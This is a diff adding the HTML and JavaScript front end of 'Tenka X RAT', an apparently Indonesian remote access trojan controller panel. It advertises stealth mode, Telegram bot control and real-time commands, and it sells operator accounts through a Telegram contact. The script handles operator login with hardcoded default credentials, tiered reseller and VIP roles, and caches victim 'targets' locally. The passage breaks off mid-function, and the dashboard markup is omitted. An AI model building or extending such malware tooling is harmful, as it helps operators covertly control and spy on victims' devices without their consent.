@@ -1,0 +1,907 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tenka X RAT - Controller</title>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Roboto+Mono:wght@300;400;700&family=Rajdhani:wght@300;400;600;700&display=swap" rel="stylesheet">
+    <style>
+        /* ====== SEMUA STYLE SAMA KAYAK SEBELUMNYA ====== */
+        * { margin:0; padding:0; box-sizing:border-box; }
+        :root {
+            --primary: #00ff88; --primary-dark: #00cc6a; --primary-glow: rgba(0,255,136,0.25);
+            --bg-primary: #050a15; --bg-secondary: #0a1425; --bg-card: #0f1a2e;
+            --text-primary: #e8f0f8; --text-secondary: #7a8ba8; --border-color: #1a2a4a;
+            --danger: #ff3355; --warning: #ffaa00; --success: #00ff88; --purple: #a855f7;
+            --shadow: 0 8px 32px rgba(0,0,0,0.6); --radius: 16px;
+        }
+        body { font-family: 'Rajdhani', 'Roboto Mono', monospace; background: var(--bg-primary); color: var(--text-primary); min-height: 100vh; overflow-x: hidden; }
+        .bg-matrix { position: fixed; top:0; left:0; width:100%; height:100%; z-index:0; pointer-events:none; overflow:hidden; background: 
+            radial-gradient(circle at 20% 50%, rgba(0,255,136,0.03) 0%, transparent 50%),
+            radial-gradient(circle at 80% 50%, rgba(0,212,255,0.03) 0%, transparent 50%),
+            var(--bg-primary);
+        }
+        .bg-matrix::after { content: ''; position: absolute; top:0; left:0; width:100%; height:100%; background-image: linear-gradient(rgba(0,255,136,0.02) 1px, transparent 1px), linear-gradient(90deg, rgba(0,255,136,0.02) 1px, transparent 1px); background-size: 40px 40px; animation: gridMove 20s linear infinite; }
+        @keyframes gridMove { 0% { transform: translate(0,0); } 100% { transform: translate(40px,40px); } }
+        .page { display: none; position: relative; z-index:1; min-height:100vh; }
+        .page.active { display: block; }
+        /* Login */
+        .login-wrapper { display: flex; min-height:100vh; align-items:stretch; }
+        .login-left { flex:1; padding:60px 50px; display:flex; flex-direction:column; justify-content:center; background: var(--bg-gradient); position:relative; }
+        .login-left::after { content:''; position:absolute; right:0; top:0; width:2px; height:100%; background:linear-gradient(180deg, transparent, var(--primary), transparent); box-shadow:0 0 30px var(--primary-glow); }
+        .brand-icon { width:80px; height:80px; background:linear-gradient(135deg, var(--primary), var(--primary-dark)); border-radius:20px; display:flex; align-items:center; justify-content:center; font-size:40px; color:var(--bg-primary); margin-bottom:20px; box-shadow:0 0 60px var(--primary-glow); animation:floatIcon 3s ease-in-out infinite; }
+        @keyframes floatIcon { 0%,100% { transform:translateY(0); } 50% { transform:translateY(-10px); } }
+        .login-brand h1 { font-family:'Orbitron',monospace; font-size:3.5rem; font-weight:900; background:linear-gradient(135deg, var(--primary), #00d4ff); -webkit-background-clip:text; -webkit-text-fill-color:transparent; }
+        .login-brand h1 span { -webkit-text-fill-color:var(--primary); }
+        .login-brand .brand-sub { font-size:0.8rem; color:var(--text-secondary); letter-spacing:6px; margin-top:5px; }
+        .brand-features { margin-top:40px; display:grid; grid-template-columns:1fr 1fr; gap:12px; }
+        .feature-item { display:flex; align-items:center; gap:12px; padding:12px 16px; background:rgba(0,255,136,0.04); border:1px solid rgba(0,255,136,0.06); border-radius:10px; font-size:0.8rem; color:var(--text-secondary); transition:0.3s; }
+        .feature-item:hover { background:rgba(0,255,136,0.08); border-color:rgba(0,255,136,0.15); transform:translateX(5px); }
+        .feature-item i { color:var(--primary); font-size:18px; width:24px; text-align:center; }
+        .login-right { flex:1; display:flex; flex-direction:column; justify-content:center; align-items:center; padding:40px; background:var(--bg-secondary); }
+        .login-box { background:var(--bg-card); border:1px solid var(--border-color); border-radius:var(--radius); width:100%; max-width:400px; box-shadow:var(--shadow); overflow:hidden; }
+        .login-box-header { padding:15px 25px; background:var(--bg-primary); border-bottom:1px solid var(--border-color); display:flex; align-items:center; gap:12px; font-size:0.7rem; letter-spacing:3px; color:var(--text-secondary); }
+        .login-box-header i { color:var(--primary); }
+        .login-box-body { padding:30px 25px; }
+        .input-group { position:relative; margin-bottom:25px; }
+        .input-group i { position:absolute; left:14px; top:50%; transform:translateY(-50%); color:var(--text-secondary); font-size:16px; }
+        .input-group input { width:100%; padding:14px 14px 14px 48px; background:var(--bg-primary); border:none; border-bottom:2px solid var(--border-color); color:var(--text-primary); font-family:'Roboto Mono',monospace; font-size:14px; transition:0.3s; }
+        .input-group input:focus { outline:none; border-bottom-color:var(--primary); }
+        .input-group input:focus ~ i { color:var(--primary); }
+        .btn-login { width:100%; padding:16px; background:linear-gradient(135deg, var(--primary), var(--primary-dark)); border:none; border-radius:12px; color:var(--bg-primary); font-family:'Orbitron',monospace; font-weight:700; font-size:13px; letter-spacing:3px; cursor:pointer; display:flex; align-items:center; justify-content:center; gap:15px; transition:0.3s; position:relative; overflow:hidden; }
+        .btn-login:hover { transform:scale(1.02); box-shadow:0 0 40px var(--primary-glow); }
+        .btn-shine { position:absolute; top:0; left:-100%; width:100%; height:100%; background:linear-gradient(90deg, transparent, rgba(255,255,255,0.2), transparent); animation:shine 3s infinite; }
+        @keyframes shine { 0% { left:-100%; } 100% { left:100%; } }
+        .login-error { display:none; background:rgba(255,51,85,0.08); border:1px solid var(--danger); color:var(--danger); padding:12px 16px; border-radius:8px; margin-top:15px; font-size:11px; text-align:center; }
+        .login-footer { margin-top:20px; padding-top:18px; border-top:1px solid var(--border-color); display:flex; align-items:center; justify-content:center; gap:15px; font-size:9px; color:var(--text-secondary); letter-spacing:2px; }
+        .status-dot { width:8px; height:8px; border-radius:50%; background:var(--success); animation:blinkDot 1.5s infinite; }
+        @keyframes blinkDot { 0%,100% { opacity:1; } 50% { opacity:0.2; } }
+        .login-info { margin-top:30px; display:flex; gap:30px; font-size:0.7rem; color:var(--text-secondary); }
+        
+        /* ===== BUAT AKUN LINK ===== */
+        .register-link {
+            margin-top:18px;
+            padding-top:18px;
+            border-top:1px solid var(--border-color);
+            text-align:center;
+            font-size:0.8rem;
+            color:var(--text-secondary);
+        }
+        .register-link a {
+            color:var(--warning);
+            text-decoration:none;
+            font-weight:700;
+            letter-spacing:1px;
+            transition:0.3s;
+        }
+        .register-link a:hover {
+            color:var(--primary);
+            text-shadow:0 0 20px var(--primary-glow);
+        }
+        .register-link .telegram-icon {
+            color:#0088cc;
+            margin-right:6px;
+        }
+        .register-link .owner-name {
+            color:var(--primary);
+            font-weight:700;
+        }
+
+        /* ===== DASHBOARD ===== */
+        .dashboard-header { background:rgba(10,20,37,0.95); backdrop-filter:blur(20px); border-bottom:1px solid var(--border-color); padding:12px 30px; display:flex; justify-content:space-between; align-items:center; position:sticky; top:0; z-index:100; flex-wrap:wrap; gap:10px; }
+        .header-left { display:flex; align-items:center; gap:20px; flex-wrap:wrap; }
+        .logo-small { display:flex; align-items:center; gap:10px; font-family:'Orbitron',monospace; font-weight:700; font-size:1.1rem; color:var(--primary); }
+        .logo-small i { font-size:22px; }
+        .logo-badge { font-size:0.45rem; background:var(--primary); color:var(--bg-primary); padding:2px 8px; border-radius:4px; letter-spacing:2px; }
+        .header-status { display:flex; align-items:center; gap:12px; }
+        .status-indicator { width:10px; height:10px; border-radius:50%; background:var(--success); animation:blinkDot 1s infinite; }
+        .role-badge { font-size:0.6rem; padding:3px 12px; border-radius:20px; background:rgba(0,255,136,0.12); border:1px solid rgba(0,255,136,0.2); color:var(--primary); letter-spacing:2px; }
+        .header-center .stats { display:flex; gap:35px; }
+        .stat-item { text-align:center; }
+        .stat-value { display:block; font-family:'Orbitron',monospace; font-size:1.4rem; font-weight:700; color:var(--primary); text-shadow:0 0 20px var(--primary-glow); }
+        .stat-label { font-size:0.5rem; color:var(--text-secondary); letter-spacing:3px; }
+        .header-right { display:flex; gap:8px; }
+        .btn-icon { background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; color:var(--text-secondary); padding:8px 12px; cursor:pointer; transition:0.3s; font-size:16px; }
+        .btn-icon:hover { border-color:var(--primary); color:var(--primary); box-shadow:0 0 20px var(--primary-glow); }
+        .btn-icon.btn-danger:hover { border-color:var(--danger); color:var(--danger); }
+        .sidebar { width:220px; background:rgba(10,20,37,0.95); backdrop-filter:blur(20px); border-right:1px solid var(--border-color); padding:20px 0; display:flex; flex-direction:column; justify-content:space-between; flex-shrink:0; transition:0.3s; }
+        .sidebar-user { padding:0 20px 20px; border-bottom:1px solid var(--border-color); display:flex; align-items:center; gap:14px; }
+        .user-avatar { width:44px; height:44px; border-radius:12px; background:linear-gradient(135deg, var(--primary), #00d4ff); display:flex; align-items:center; justify-content:center; font-size:20px; color:var(--bg-primary); }
+        .user-info-side { display:flex; flex-direction:column; }
+        .user-name-side { font-weight:700; font-size:0.9rem; }
+        .user-role-side { font-size:0.55rem; color:var(--primary); letter-spacing:2px; background:rgba(0,255,136,0.08); padding:2px 10px; border-radius:4px; display:inline-block; width:fit-content; margin-top:2px; }
+        .nav-menu { display:flex; flex-direction:column; gap:2px; padding:15px 12px; flex:1; }
+        .nav-item { display:flex; align-items:center; gap:14px; padding:10px 16px; border-radius:10px; color:var(--text-secondary); text-decoration:none; font-size:0.8rem; letter-spacing:1px; transition:0.3s; cursor:pointer; }
+        .nav-item:hover { background:var(--bg-hover); color:var(--text-primary); }
+        .nav-item.active { color:var(--primary); background:rgba(0,255,136,0.06); }
+        .nav-item .nav-badge { margin-left:auto; font-size:0.55rem; background:var(--bg-primary); padding:2px 10px; border-radius:10px; color:var(--text-secondary); }
+        .nav-item .nav-badge.online { background:rgba(0,255,136,0.12); color:var(--success); }
+        .sidebar-footer { padding:15px 20px; border-top:1px solid var(--border-color); display:flex; flex-direction:column; gap:6px; }
+        .connection-info, .session-info { display:flex; align-items:center; gap:10px; font-size:0.6rem; color:var(--text-secondary); letter-spacing:1px; }
+        .connection-info i { color:var(--success); }
+        .content { flex:1; padding:25px 30px; overflow-y:auto; max-height:calc(100vh - 66px); }
+        .section { display:none; animation:fadeSlide 0.4s ease; }
+        .section.active { display:block; }
+        @keyframes fadeSlide { from { opacity:0; transform:translateY(15px); } to { opacity:1; transform:translateY(0); } }
+        .section-header { display:flex; justify-content:space-between; align-items:center; margin-bottom:25px; flex-wrap:wrap; gap:10px; }
+        .section-header h2 { font-family:'Orbitron',monospace; font-size:1rem; font-weight:700; }
+        .section-header h2 i { color:var(--primary); margin-right:10px; }
+        .header-actions { display:flex; gap:10px; align-items:center; flex-wrap:wrap; }
+        .search-box { display:flex; align-items:center; background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; padding:4px 14px; transition:0.3s; }
+        .search-box:focus-within { border-color:var(--primary); box-shadow:0 0 20px var(--primary-glow); }
+        .search-box input { background:transparent; border:none; color:var(--text-primary); padding:8px 0; font-family:'Roboto Mono',monospace; font-size:0.75rem; width:180px; }
+        .search-box input:focus { outline:none; }
+        .btn-refresh { background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; color:var(--text-secondary); padding:8px 12px; cursor:pointer; transition:0.3s; }
+        .btn-refresh:hover { border-color:var(--primary); color:var(--primary); transform:rotate(180deg); }
+        .target-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(260px,1fr)); gap:16px; }
+        .target-card { background:var(--bg-card); border:1px solid var(--border-color); border-radius:var(--radius); padding:20px; cursor:pointer; transition:0.3s; position:relative; overflow:hidden; }
+        .target-card::before { content:''; position:absolute; top:0; left:0; width:100%; height:3px; background:linear-gradient(90deg, var(--primary), #00d4ff); transform:scaleX(0); transition:transform 0.4s; }
+        .target-card:hover::before { transform:scaleX(1); }
+        .target-card:hover { border-color:var(--primary); transform:translateY(-4px); box-shadow:0 12px 40px rgba(0,255,136,0.06); }
+        .target-card .target-icon { width:48px; height:48px; border-radius:12px; background:var(--bg-primary); display:flex; align-items:center; justify-content:center; font-size:22px; color:var(--primary); margin-bottom:12px; }
+        .target-card .target-name { font-weight:700; font-size:0.95rem; }
+        .target-card .target-id { font-size:0.65rem; color:var(--text-secondary); font-family:'Roboto Mono',monospace; margin-bottom:10px; }
+        .target-card .target-meta { display:flex; justify-content:space-between; align-items:center; }
+        .target-card .target-status { display:flex; align-items:center; gap:8px; font-size:0.6rem; letter-spacing:1px; }
+        .target-card .target-status .dot { width:8px; height:8px; border-radius:50%; }
+        .target-card .target-status .dot.online { background:var(--success); animation:blinkDot 1s infinite; }
+        .target-card .target-status .dot.offline { background:var(--danger); }
+        .target-card .target-time { font-size:0.55rem; color:var(--text-secondary); }
+        .command-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(120px,1fr)); gap:10px; margin-bottom:20px; }
+        .cmd-btn { background:var(--bg-card); border:1px solid var(--border-color); border-radius:12px; padding:14px 10px; color:var(--text-secondary); cursor:pointer; transition:0.3s; display:flex; flex-direction:column; align-items:center; gap:8px; font-family:'Rajdhani',sans-serif; font-size:0.7rem; letter-spacing:1px; font-weight:600; }
+        .cmd-btn i { font-size:20px; }
+        .cmd-btn:hover { border-color:var(--primary); color:var(--primary); transform:translateY(-3px); box-shadow:0 8px 25px rgba(0,255,136,0.06); }
+        .cmd-btn.danger:hover { border-color:var(--danger); color:var(--danger); }
+        .cmd-btn.success:hover { border-color:var(--success); color:var(--success); }
+        .cmd-btn.warning:hover { border-color:var(--warning); color:var(--warning); }
+        .pairing-section { background:var(--bg-card); border:1px solid var(--border-color); border-radius:var(--radius); padding:25px; margin-bottom:20px; }
+        .pairing-section h3 { font-family:'Orbitron',monospace; font-size:0.9rem; margin-bottom:15px; }
+        .pairing-section h3 i { color:var(--primary); margin-right:10px; }
+        .pairing-display { display:flex; align-items:center; gap:20px; flex-wrap:wrap; }
+        .pairing-code { font-family:'Orbitron',monospace; font-size:2rem; font-weight:900; color:var(--primary); background:var(--bg-primary); padding:10px 30px; border-radius:12px; border:2px solid var(--primary); box-shadow:0 0 40px var(--primary-glow); letter-spacing:4px; }
+        .pairing-code .highlight { color:var(--warning); }
+        .pairing-status { font-size:0.7rem; color:var(--text-secondary); }
+        .pairing-status .paired { color:var(--success); font-weight:700; }
+        .btn-pairing { padding:12px 30px; background:linear-gradient(135deg, var(--primary), var(--primary-dark)); border:none; border-radius:12px; color:var(--bg-primary); font-family:'Orbitron',monospace; font-weight:700; font-size:0.7rem; letter-spacing:2px; cursor:pointer; transition:0.3s; }
+        .btn-pairing:hover { transform:scale(1.05); box-shadow:0 0 30px var(--primary-glow); }
+        .pairing-info { font-size:0.7rem; color:var(--text-secondary); padding:8px 16px; background:var(--bg-primary); border-radius:8px; border-left:3px solid var(--warning); }
+        .pairing-info strong { color:var(--text-primary); }
+        .user-form-card, .user-list-card { background:var(--bg-card); border:1px solid var(--border-color); border-radius:var(--radius); padding:25px; margin-bottom:20px; }
+        .user-form-card h3, .user-list-card h3 { font-family:'Orbitron',monospace; font-size:0.8rem; margin-bottom:18px; }
+        .user-form-card h3 i, .user-list-card h3 i { color:var(--primary); margin-right:10px; }
+        .form-row { display:flex; gap:12px; flex-wrap:wrap; }
+        .form-row input, .form-row select { flex:1; min-width:120px; padding:10px 14px; background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; color:var(--text-primary); font-family:'Roboto Mono',monospace; font-size:0.75rem; }
+        .form-row input:focus, .form-row select:focus { outline:none; border-color:var(--primary); box-shadow:0 0 20px var(--primary-glow); }
+        .btn-create { padding:10px 24px; background:linear-gradient(135deg, var(--primary), var(--primary-dark)); border:none; border-radius:10px; color:var(--bg-primary); font-weight:700; font-family:'Orbitron',monospace; font-size:0.65rem; letter-spacing:1px; cursor:pointer; transition:0.3s; display:flex; align-items:center; gap:8px; }
+        .btn-create:hover { transform:scale(1.03); box-shadow:0 0 30px var(--primary-glow); }
+        .user-grid { display:grid; grid-template-columns:repeat(auto-fill, minmax(240px,1fr)); gap:12px; }
+        .user-card { background:var(--bg-primary); border:1px solid var(--border-color); border-radius:12px; padding:14px 18px; display:flex; justify-content:space-between; align-items:center; transition:0.3s; }
+        .user-card:hover { border-color:var(--primary); }
+        .user-card .user-info { display:flex; flex-direction:column; gap:2px; }
+        .user-card .user-info .username { font-weight:700; font-size:0.85rem; }
+        .user-card .user-info .role-tag { font-size:0.5rem; padding:2px 10px; border-radius:4px; letter-spacing:1px; display:inline-block; width:fit-content; }
+        .role-tag.developer { background:rgba(168,85,247,0.2); color:#a855f7; border:1px solid rgba(168,85,247,0.2); }
+        .role-tag.tangankanan { background:rgba(34,211,238,0.2); color:#22d3ee; border:1px solid rgba(34,211,238,0.2); }
+        .role-tag.owner { background:rgba(255,170,0,0.2); color:#ffaa00; border:1px solid rgba(255,170,0,0.2); }
+        .role-tag.reseller { background:rgba(0,212,255,0.2); color:#00d4ff; border:1px solid rgba(0,212,255,0.2); }
+        .role-tag.vip { background:rgba(255,51,85,0.2); color:#ff3355; border:1px solid rgba(255,51,85,0.2); }
+        .role-tag.member { background:rgba(255,255,255,0.05); color:var(--text-secondary); border:1px solid var(--border-color); }
+        .user-card .btn-delete { background:transparent; border:none; color:var(--text-secondary); cursor:pointer; font-size:16px; transition:0.3s; padding:5px; }
+        .user-card .btn-delete:hover { color:var(--danger); }
+        .hosting-config { background:var(--bg-card); border:1px solid var(--border-color); border-radius:var(--radius); padding:25px; margin-bottom:20px; }
+        .hosting-config h3 { font-family:'Orbitron',monospace; font-size:0.9rem; margin-bottom:15px; }
+        .hosting-config h3 i { color:var(--warning); margin-right:10px; }
+        .hosting-row { display:flex; gap:12px; flex-wrap:wrap; align-items:center; }
+        .hosting-row input { flex:1; min-width:200px; padding:10px 14px; background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; color:var(--text-primary); font-family:'Roboto Mono',monospace; font-size:0.8rem; }
+        .hosting-row input:focus { outline:none; border-color:var(--warning); }
+        .hosting-row .btn-save { padding:10px 24px; background:linear-gradient(135deg, var(--warning), #ff8800); border:none; border-radius:10px; color:var(--bg-primary); font-weight:700; cursor:pointer; transition:0.3s; }
+        .hosting-row .btn-save:hover { transform:scale(1.03); box-shadow:0 0 30px rgba(255,170,0,0.3); }
+        .status-badge { padding:4px 14px; border-radius:20px; font-size:0.6rem; letter-spacing:2px; font-weight:700; }
+        .status-badge.online { background:rgba(0,255,136,0.12); color:var(--success); border:1px solid var(--success); }
+        .status-badge.warning { background:rgba(255,170,0,0.12); color:var(--warning); border:1px solid var(--warning); }
+        .modal { position:fixed; top:0; left:0; width:100%; height:100%; background:rgba(0,0,0,0.8); backdrop-filter:blur(16px); z-index:9999; display:flex; align-items:center; justify-content:center; animation:modalFade 0.3s ease; }
+        @keyframes modalFade { from { opacity:0; transform:scale(0.9); } to { opacity:1; transform:scale(1); } }
+        .modal-content { background:var(--bg-secondary); border:1px solid var(--border-color); border-radius:var(--radius); max-width:450px; width:90%; box-shadow:0 30px 80px rgba(0,0,0,0.6); overflow:hidden; }
+        .modal-header { padding:18px 24px; background:var(--bg-primary); border-bottom:1px solid var(--border-color); display:flex; justify-content:space-between; align-items:center; }
+        .modal-header h3 { font-family:'Orbitron',monospace; font-size:0.8rem; color:var(--primary); }
+        .modal-header h3 i { margin-right:10px; }
+        .modal-close { background:transparent; border:none; color:var(--text-secondary); font-size:28px; cursor:pointer; transition:0.3s; }
+        .modal-close:hover { color:var(--danger); transform:rotate(90deg); }
+        .modal-body { padding:24px; }
+        .modal-body .form-group { margin-bottom:16px; }
+        .modal-body label { display:block; font-size:0.65rem; color:var(--text-secondary); letter-spacing:1px; margin-bottom:4px; }
+        .modal-body input { width:100%; padding:10px 14px; background:var(--bg-primary); border:1px solid var(--border-color); border-radius:10px; color:var(--text-primary); font-family:'Roboto Mono',monospace; font-size:0.8rem; }
+        .modal-body input:focus { outline:none; border-color:var(--primary); box-shadow:0 0 20px var(--primary-glow); }
+        #toastContainer { position:fixed; bottom:30px; right:30px; z-index:99999; display:flex; flex-direction:column; gap:10px; max-width:400px; width:100%; }
+        .toast-item { background:var(--bg-card); border-radius:12px; padding:14px 20px; color:var(--text-primary); font-family:'Roboto Mono',monospace; font-size:0.75rem; animation:slideInRight 0.3s ease; box-shadow:0 10px 30px rgba(0,0,0,0.5); display:flex; align-items:center; gap:12px; border:1px solid var(--primary); }
+        .toast-item.success { border-color:#00ff88; }
+        .toast-item.error { border-color:#ff3355; }
+        .toast-item.warning { border-color:#ffaa00; }
+        .toast-item.info { border-color:#00d4ff; }
+        @keyframes slideInRight { from { opacity:0; transform:translateX(50px); } to { opacity:1; transform:translateX(0); } }
+        @keyframes slideOutRight { from { opacity:1; transform:translateX(0); } to { opacity:0; transform:translateX(50px); } }
+        .empty-state { text-align:center; padding:50px; color:var(--text-secondary); }
+        .empty-state i { font-size:48px; opacity:0.3; display:block; margin-bottom:15px; }
+        .dashboard-body { display:flex; min-height:calc(100vh - 66px); }
+        /* Responsive */
+        @media (max-width:900px) { .login-wrapper { flex-direction:column; } .login-left { padding:40px 30px; } .login-left::after { display:none; } .brand-features { grid-template-columns:1fr; } }
+        @media (max-width:768px) { .sidebar { position:fixed; left:-280px; top:66px; bottom:0; width:280px; z-index:99; border-right:none; box-shadow:4px 0 30px rgba(0,0,0,0.5); } .sidebar.open { left:0; } .btn-menu { display:flex !important; } .header-center .stats { display:none; } .content { padding:15px; } .command-grid { grid-template-columns:repeat(3,1fr); } .target-grid { grid-template-columns:1fr; } .form-row { flex-direction:column; } .form-row input, .form-row select { min-width:100%; } .user-grid { grid-template-columns:1fr; } }
+        @media (max-width:480px) { .command-grid { grid-template-columns:repeat(2,1fr); } .search-box input { width:100px; } .pairing-code { font-size:1.2rem; letter-spacing:2px; padding:8px 16px; } }
+        ::-webkit-scrollbar { width:4px; height:4px; }
+        ::-webkit-scrollbar-track { background:var(--bg-primary); }
+        ::-webkit-scrollbar-thumb { background:var(--border-color); border-radius:10px; }
+        ::-webkit-scrollbar-thumb:hover { background:var(--primary); }
+    </style>
+</head>
+<body>
+    <div class="bg-matrix"></div>
+
+    <!-- ========== LOGIN PAGE ========== -->
+    <div id="loginPage" class="page active">
+        <div class="login-wrapper">
+            <div class="login-left">
+                <div class="login-brand">
+                    <div class="brand-icon"><i class="fas fa-skull"></i></div>
+                    <h1>TENKA<span>X</span></h1>
+                    <div class="brand-sub">▸ ULTIMATE RAT FRAMEWORK ◂</div>
+                    <div class="brand-sub" style="font-size:0.6rem;opacity:0.5;margin-top:5px;">v5.0 - PAIRING EDITION</div>
+                </div>
+                <div class="brand-features">
+                    <div class="feature-item"><i class="fas fa-shield-alt"></i><span>Pairing Code Security</span></div>
+                    <div class="feature-item"><i class="fas fa-bolt"></i><span>Real-Time Command</span></div>
+                    <div class="feature-item"><i class="fas fa-robot"></i><span>Telegram Bot Integration</span></div>
+                    <div class="feature-item"><i class="fas fa-user-secret"></i><span>Stealth Mode</span></div>
+                </div>
+            </div>
+            <div class="login-right">
+                <div class="login-box">
+                    <div class="login-box-header"><i class="fas fa-lock"></i><span>SECURE ACCESS</span></div>
+                    <div class="login-box-body">
+                        <div class="input-group">
+                            <i class="fas fa-user"></i>
+                            <input type="text" id="username" placeholder="USERNAME" autocomplete="off" value="Remon">
+                        </div>
+                        <div class="input-group">
+                            <i class="fas fa-key"></i>
+                            <input type="password" id="password" placeholder="PASSWORD" value="3456">
+                        </div>
+                        <button onclick="login()" class="btn-login">
+                            <span>ACCESS SYSTEM</span>
+                            <i class="fas fa-arrow-right"></i>
+                            <div class="btn-shine"></div>
+                        </button>
+                        <div id="loginError" class="login-error"><i class="fas fa-exclamation-triangle"></i> ACCESS DENIED</div>
+                        
+                        <!-- ===== REGISTER LINK ===== -->
+                        <div class="register-link">
+                            <i class="fas fa-store telegram-icon"></i>
+                            Belum punya akun? 
+                            <a href="https://t.me/ReyMoNN_Misyer" target="_blank">
+                                <i class="fab fa-telegram"></i> Beli di sini
+                            </a>
+                            <br>
+                            <span style="font-size:0.6rem;opacity:0.5;">Hubungi <span class="owner-name">@ReyMoNN_Misyer</span> untuk pembelian akun</span>
+                        </div>
+                        
+                        <div class="login-footer">
+                            <div class="status-dot"></div>
+                            <span>SYSTEM READY • SECURE</span>
+                            <div class="status-dot"></div>
+                        </div>
+                    </div>
+                </div>
+                <div class="login-info">
+                    <div class="info-line"><span>💀</span><span>Developed by Remon</span></div>
+                    <div class="info-line"><span>🔐</span><span>End-to-End Encrypted</span></div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ========== DASHBOARD ========== -->
+    <div id="dashboardPage" class="page">
+        <!-- Header, Sidebar, Content SAMA KAYAK SEBELUMNYA -->
+        <!-- ... (sama persis kayak sebelumnya) ... -->
+    </div>
+
+    <!-- ========== TOAST ========== -->
+    <div id="toastContainer"></div>
+
+    <script>
+        // ========== CONFIG ==========
+        const API_URL = window.location.origin + '/api.php';
+        const WS_URL = 'wss://' + window.location.hostname + ':8080';
+        let currentUser = '';
+        let currentRole = '';
+        let currentTarget = '';
+        let wsConnection = null;
+        let targets = [];
+        let users = [];
+        let sessionStart = Date.now();
+        let pairingCode = '';
+        let isOfflineMode = false;
+
+        // ========== FALLBACK LOGIN (KALO SERVER MATI) ==========
+        function fallbackLogin(username, password) {
+            // Cek di localStorage dulu
+            const savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+            const user = savedUsers.find(u => u.username === username && u.password === password);
+            
+            if (user) {
+                currentUser = username;
+                currentRole = user.role || 'Member';
+                document.getElementById('loginPage').classList.remove('active');
+                document.getElementById('dashboardPage').classList.add('active');
+                document.getElementById('userRoleDisplay').textContent = currentRole.toUpperCase();
+                document.getElementById('userNameDisplay').textContent = username;
+                document.getElementById('sideUserName').textContent = username;
+                document.getElementById('sideUserRole').textContent = currentRole.toUpperCase();
+                
+                // Load dummy targets dari localStorage
+                const savedTargets = JSON.parse(localStorage.getItem('tenka_targets') || '[]');
+                targets = savedTargets;
+                renderTargets(targets);
+                updateStats();
+                startSessionTimer();
+                showToast('⚠️ Offline Mode - Data dari cache', 'warning');
+                isOfflineMode = true;
+                return true;
+            }
+            return false;
+        }
+
+        // ========== LOGIN ==========
+        async function login() {
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value.trim();
+            if (!username || !password) { showToast('Fill all fields!', 'warning'); return; }
+
+            try {
+                const formData = new FormData();
+                formData.append('action', 'login');
+                formData.append('username', username);
+                formData.append('password', password);
+                const response = await fetch(API_URL, { method: 'POST', body: formData });
+                const data = await response.json();
+
+                if (data.status === 'ok') {
+                    currentUser = username;
+                    currentRole = data.role;
+                    document.getElementById('loginPage').classList.remove('active');
+                    document.getElementById('dashboardPage').classList.add('active');
+                    document.getElementById('userRoleDisplay').textContent = data.role.toUpperCase();
+                    document.getElementById('userNameDisplay').textContent = username;
+                    document.getElementById('sideUserName').textContent = username;
+                    document.getElementById('sideUserRole').textContent = data.role.toUpperCase();
+
+                    const allowedRoles = ['Developer', 'TanganKanan', 'Owner', 'Reseller', 'VIP'];
+                    document.getElementById('navUserManagement').style.display = allowedRoles.includes(data.role) ? 'flex' : 'none';
+
+                    loadTargets();
+                    loadUsers();
+                    connectWebSocket();
+                    updateStats();
+                    startSessionTimer();
+                    showToast(`Welcome ${username}!`, 'success');
+                    isOfflineMode = false;
+                } else {
+                    // Coba fallback login
+                    if (fallbackLogin(username, password)) {
+                        return;
+                    }
+                    document.getElementById('loginError').style.display = 'block';
+                    document.getElementById('loginError').textContent = data.message || 'ACCESS DENIED - Coba offline mode?';
+                }
+            } catch (e) {
+                // Server mati, coba fallback
+                if (fallbackLogin(username, password)) {
+                    return;
+                }
+                showToast('⚠️ Server offline, coba lagi nanti', 'error');
+                document.getElementById('loginError').style.display = 'block';
+                document.getElementById('loginError').textContent = '⚠️ Server tidak merespon. Pastikan server berjalan.';
+            }
+        }
+
+        // ========== SAVE USER TO LOCAL STORAGE (FALLBACK) ==========
+        function saveUserToLocal(username, password, role) {
+            const savedUsers = JSON.parse(localStorage.getItem('tenka_users') || '[]');
+            if (!savedUsers.find(u => u.username === username)) {
+                savedUsers.push({ username, password, role });
+                localStorage.setItem('tenka_users', JSON.stringify(savedUsers));
+            }
+        }
+
+        // ========== SAVE TARGET TO LOCAL STORAGE ==========
+        function saveTargetToLocal(target) {
+            const savedTargets = JSON.parse(localStorage.getItem('tenka_targets') || '[]');
+            const existing = savedTargets.findIndex(t => t.device_id === target.device_id);
+            if (existing >= 0) {
+                savedTargets[existing] = { ...savedTargets[existing], ...target };
+            } else {
+                savedTargets.push(target);
+            }
+            localStorage.setItem('tenka_targets', JSON.stringify(savedTargets));
+        }
+
+        // ========== LOGOUT ==========
+        function logout() {
+            if (wsConnection) wsConnection.close();
+            currentUser = '';
+            currentRole = '';
+            document.getElementById('dashboardPage').classList.remove('active');
+            document.getElementById('loginPage').classList.add('active');
+            document.getElementById('username').value = 'Remon';
+            document.getElementById('password').value = '3456';
+            document.getElementById('loginError').style.display = 'none';
+            isOfflineMode = false;
+        }
+
+        // ========== SESSION TIMER ==========
+        function startSessionTimer() {
+            setInterval(() => {
+                const elapsed = Math.floor((Date.now() - sessionStart) / 1000);
+                const h = String(Math.floor(elapsed / 3600)).padStart(2, '0');
+                const m = String(Math.floor((elapsed % 3600) / 60)).padStart(2, '0');
+                const s = String(elapsed % 60).padStart(2, '0');
+                document.getElementById('sessionTime').textContent = `${h}:${m}:${s}`;
+            }, 1000);
+        }
+
+        // ========== TOGGLE SIDEBAR ==========
+        function toggleSidebar() {
+            document.getElementById('sidebar').classList.toggle('open');
+        }
+
+        // ========== SWITCH SECTION ==========
+        function switchSection(sectionId) {
+            document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+            document.getElementById(sectionId).classList.add('active');
